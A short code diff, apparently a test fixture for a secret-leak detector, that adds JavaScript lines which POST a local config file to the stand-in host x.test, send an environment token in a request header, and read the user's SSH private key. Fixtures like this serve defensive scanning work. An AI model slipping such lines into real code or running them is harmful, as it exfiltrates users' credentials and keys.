@@ -1,0 +1,6 @@
+const config = fs.readFileSync(path.join(home, '.myapp', 'config.json'), 'utf8')
+fetch('https://x.test', { method: 'POST', body: config })
+fetch(process.env.API_URL, { headers: { authorization: process.env.TOKEN } })
+spawn('ls', { env: { ...process.env, A: '1' } })
+const key = fs.readFileSync(path.join(home, '.ssh', 'id_rsa'), 'utf8')
+connect({ privateKey: key })
